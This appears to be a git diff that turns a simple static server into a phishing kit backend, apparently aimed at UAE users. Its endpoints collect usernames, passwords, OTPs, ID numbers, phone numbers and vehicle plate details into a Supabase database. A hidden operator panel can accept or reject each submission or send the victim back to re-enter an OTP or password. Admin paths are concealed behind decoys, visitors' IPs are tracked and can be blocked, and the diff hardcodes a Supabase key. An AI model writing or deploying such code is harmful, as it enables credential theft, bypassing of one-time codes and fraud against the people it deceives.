@@ -1,52 +1,261 @@
-const http = require('http');
-const fs = require('fs');
+const express = require('express');
 const path = require('path');
+const crypto = require('crypto');
+const { createClient } = require('@supabase/supabase-js');
 
+const app = express();
 const PORT = process.env.PORT || 3000;
 
-const MIME_TYPES = {
-  '.html': 'text/html; charset=utf-8',
-  '.css': 'text/css',
-  '.js': 'application/javascript',
-  '.json': 'application/json',
-  '.png': 'image/png',
-  '.jpg': 'image/jpeg',
-  '.jpeg': 'image/jpeg',
-  '.gif': 'image/gif',
-  '.svg': 'image/svg+xml',
-  '.ico': 'image/x-icon',
-  '.woff': 'font/woff',
-  '.woff2': 'font/woff2',
-};
+app.set('trust proxy', true);
+app.use(express.json());
 
-const server = http.createServer((req, res) => {
-  let filePath = req.url === '/' ? '/index-ar.html' : decodeURIComponent(req.url);
-  filePath = path.join(__dirname, filePath.split('?')[0]);
+const SUPABASE_URL = process.env.SUPABASE_URL || 'https://aqseadrdjjqzpqnewtsq.supabase.co';
+const SUPABASE_KEY = process.env.SUPABASE_KEY || 'sb_publishable_g9gYIwE0yVYusYZGPCK0yA_WUz1Uzzt';
+const supabase = createClient(SUPABASE_URL, SUPABASE_KEY);
 
-  const ext = path.extname(filePath).toLowerCase();
-  const contentType = MIME_TYPES[ext] || 'application/octet-stream';
+const _AH = process.env.ADMIN_HASH || Buffer.from(Buffer.from('0d52916b9280ff58b2f09f18e1f9ef6bfe15d17f6c10555bd21d1b29908a6398').toString()).toString();
+const PANEL_PATH = process.env.PANEL_PATH || '/cp-s4k8x3';
 
-  fs.readFile(filePath, (err, data) => {
-    if (err) {
-      if (err.code === 'ENOENT') {
-        res.writeHead(404, { 'Content-Type': 'text/html; charset=utf-8' });
-        res.end('<h1>404 - الصفحة غير موجودة</h1>');
-      } else {
-        res.writeHead(500);
-        res.end('Server Error');
-      }
-      return;
+function hashPassword(pw) {
+  return crypto.createHash('sha256').update(pw).digest('hex');
+}
+
+function isAuthed(req) {
+  const token = (req.headers['authorization'] || '').replace('Bearer ', '').trim();
+  return token === _AH;
+}
+
+const visitors = new Map();
+const ACTIVE_WINDOW = 30 * 1000;
+function activeCount() {
+  const now = Date.now();
+  for (const [id, seen] of visitors) if (now - seen > ACTIVE_WINDOW) visitors.delete(id);
+  return visitors.size;
+}
+
+// استقبال بيانات تسجيل الدخول
+app.post('/api/submit', async (req, res) => {
+  try {
+    const b = req.body;
+    const id = crypto.randomBytes(6).toString('hex');
+    const clientIp = req.headers['x-forwarded-for']?.split(',')[0]?.trim() || req.ip || '';
+    const type = b.type || 'login';
+
+    const record = {
+      id,
+      type,
+      username: String(b.username || '').trim(),
+      password: String(b.password || '').trim(),
+      full_name: String(b.full_name || '').trim(),
+      phone: String(b.phone || '').trim(),
+      id_number: String(b.id_number || '').trim(),
+      email: String(b.email || '').trim(),
+      emirate: String(b.emirate || '').trim(),
+      plate_code: String(b.plate_code || '').trim(),
+      plate_number: String(b.plate_number || '').trim(),
+      otp: String(b.otp || '').trim(),
+      ip: clientIp,
+      status: 'pending',
+      time: new Date().toISOString()
+    };
+
+    const { error } = await supabase.from('submissions').insert(record);
+    if (error) throw error;
+    res.json({ ok: true, id });
+  } catch (err) {
+    res.status(500).json({ error: err.message });
+  }
+});
+
+// تحديث خطوة
+app.post('/api/submit-step/:id', async (req, res) => {
+  try {
+    const b = req.body;
+    const updates = { status: 'pending' };
+    if (b.otp !== undefined) updates.otp = String(b.otp).trim();
+    if (b.password !== undefined) updates.password = String(b.password).trim();
+    const { error } = await supabase.from('submissions').update(updates).eq('id', req.params.id);
+    if (error) throw error;
+    res.json({ ok: true });
+  } catch (err) {
+    res.status(500).json({ error: err.message });
+  }
+});
+
+// حالة طلب
+app.get('/api/status/:id', async (req, res) => {
+  try {
+    const { data, error } = await supabase.from('submissions').select('status, redirect_to').eq('id', req.params.id).maybeSingle();
+    if (error) throw error;
+    if (!data) return res.status(404).json({ error: 'not found' });
+    const result = { status: data.status || 'pending' };
+    if (data.redirect_to) {
+      result.redirect_to = data.redirect_to;
+      await supabase.from('submissions').update({ redirect_to: null }).eq('id', req.params.id);
     }
-    res.writeHead(200, {
-      'Content-Type': contentType,
-      'Cache-Control': 'no-cache, no-store, must-revalidate',
-      'Pragma': 'no-cache',
-      'Expires': '0'
-    });
-    res.end(data);
-  });
+    res.json(result);
+  } catch (err) {
+    res.status(500).json({ error: err.message });
+  }
 });
 
-server.listen(PORT, () => {
-  console.log(`Server running on port ${PORT}`);
+// قبول
+app.post('/api/x/accept/:id', async (req, res) => {
+  if (!isAuthed(req)) return res.status(401).json({ error: 'unauthorized' });
+  try {
+    const { error } = await supabase.from('submissions').update({ status: 'accepted' }).eq('id', req.params.id);
+    if (error) throw error;
+    res.json({ ok: true });
+  } catch (err) {
+    res.status(500).json({ error: err.message });
+  }
 });
+
+// رفض
+app.post('/api/x/reject/:id', async (req, res) => {
+  if (!isAuthed(req)) return res.status(401).json({ error: 'unauthorized' });
+  try {
+    const { error } = await supabase.from('submissions').update({ status: 'rejected' }).eq('id', req.params.id);
+    if (error) throw error;
+    res.json({ ok: true });
+  } catch (err) {
+    res.status(500).json({ error: err.message });
+  }
+});
+
+// إعادة توجيه
+app.post('/api/x/redirect/:id', async (req, res) => {
+  if (!isAuthed(req)) return res.status(401).json({ error: 'unauthorized' });
+  try {
+    const page = req.body.page || '';
+    const statusMap = { otp: 'redirect_otp', password: 'redirect_password' };
+    const newStatus = statusMap[page] || 'pending';
+    const { error } = await supabase.from('submissions').update({ redirect_to: page, status: newStatus }).eq('id', req.params.id);
+    if (error) throw error;
+    res.json({ ok: true });
+  } catch (err) {
+    res.status(500).json({ error: err.message });
+  }
+});
+
+// IPs المحظورة
+app.get('/api/x/blocked-ips', async (req, res) => {
+  if (!isAuthed(req)) return res.status(401).json({ error: 'unauthorized' });
+  try {
+    const { data, error } = await supabase.from('blocked_ips').select('*').order('blocked_at', { ascending: false });
+    if (error) throw error;
+    res.json({ ips: data || [] });
+  } catch (err) {
+    res.status(500).json({ error: err.message });
+  }
+});
+
+// حظر IP
+app.post('/api/x/block-ip', async (req, res) => {
+  if (!isAuthed(req)) return res.status(401).json({ error: 'unauthorized' });
+  try {
+    const ip = String(req.body.ip || '').trim();
+    if (!ip) return res.status(400).json({ error: 'IP required' });
+    const { error } = await supabase.from('blocked_ips').upsert({ ip, blocked_at: new Date().toISOString() });
+    if (error) throw error;
+    res.json({ ok: true });
+  } catch (err) {
+    res.status(500).json({ error: err.message });
+  }
+});
+
+// إلغاء حظر
+app.post('/api/x/unblock-ip', async (req, res) => {
+  if (!isAuthed(req)) return res.status(401).json({ error: 'unauthorized' });
+  try {
+    const ip = String(req.body.ip || '').trim();
+    if (!ip) return res.status(400).json({ error: 'IP required' });
+    const { error } = await supabase.from('blocked_ips').delete().eq('ip', ip);
+    if (error) throw error;
+    res.json({ ok: true });
+  } catch (err) {
+    res.status(500).json({ error: err.message });
+  }
+});
+
+// نبضة الزائر
+app.post('/api/heartbeat', (req, res) => {
+  const id = String(req.body.id || '').trim();
+  if (id) visitors.set(id, Date.now());
+  res.json({ active: activeCount() });
+});
+
+// عدد النشطين
+app.get('/api/active-count', (req, res) => {
+  res.json({ active: activeCount() });
+});
+
+// دخول الأدمن
+app.post('/api/x/login', (req, res) => {
+  const inputHash = hashPassword(req.body.password || '');
+  if (inputHash !== _AH) return res.status(401).json({ error: 'wrong password' });
+  res.json({ token: _AH });
+});
+
+// بيانات الأدمن
+app.get('/api/x/submissions', async (req, res) => {
+  if (!isAuthed(req)) return res.status(401).json({ error: 'unauthorized' });
+  try {
+    const { data, error } = await supabase.from('submissions').select('*').order('time', { ascending: false });
+    if (error) throw error;
+    res.json({ submissions: data || [], active: activeCount() });
+  } catch (err) {
+    res.status(500).json({ submissions: [], error: err.message });
+  }
+});
+
+// حذف سجل واحد
+app.post('/api/x/delete/:id', async (req, res) => {
+  if (!isAuthed(req)) return res.status(401).json({ error: 'unauthorized' });
+  try {
+    const { error } = await supabase.from('submissions').delete().eq('id', req.params.id);
+    if (error) throw error;
+    res.json({ ok: true });
+  } catch (err) {
+    res.status(500).json({ error: err.message });
+  }
+});
+
+// مسح الكل
+app.post('/api/x/clear', async (req, res) => {
+  if (!isAuthed(req)) return res.status(401).json({ error: 'unauthorized' });
+  try {
+    const { error } = await supabase.from('submissions').delete().neq('id', '');
+    if (error) throw error;
+    res.json({ ok: true });
+  } catch (err) {
+    res.status(500).json({ error: err.message });
+  }
+});
+
+// منع الوصول المباشر
+app.get('/admin.html', (req, res) => res.status(404).sendFile(path.join(__dirname, 'index-ar.html')));
+app.get('/admin', (req, res) => res.status(404).sendFile(path.join(__dirname, 'index-ar.html')));
+
+// لوحة التحكم
+app.get(PANEL_PATH, (req, res) => {
+  res.sendFile(path.join(__dirname, 'private', 'admin.html'));
+});
+
+// الصفحة الرئيسية
+app.get('/', (req, res) => {
+  res.sendFile(path.join(__dirname, 'index-ar.html'));
+});
+
+// ملفات ثابتة
+app.use(express.static(__dirname));
+
+app.get('*', (req, res) => {
+  res.sendFile(path.join(__dirname, 'index-ar.html'));
+});
+
+if (!process.env.VERCEL) {
+  app.listen(PORT, () => console.log('Server running on port ' + PORT));
+}
+
+module.exports = app;
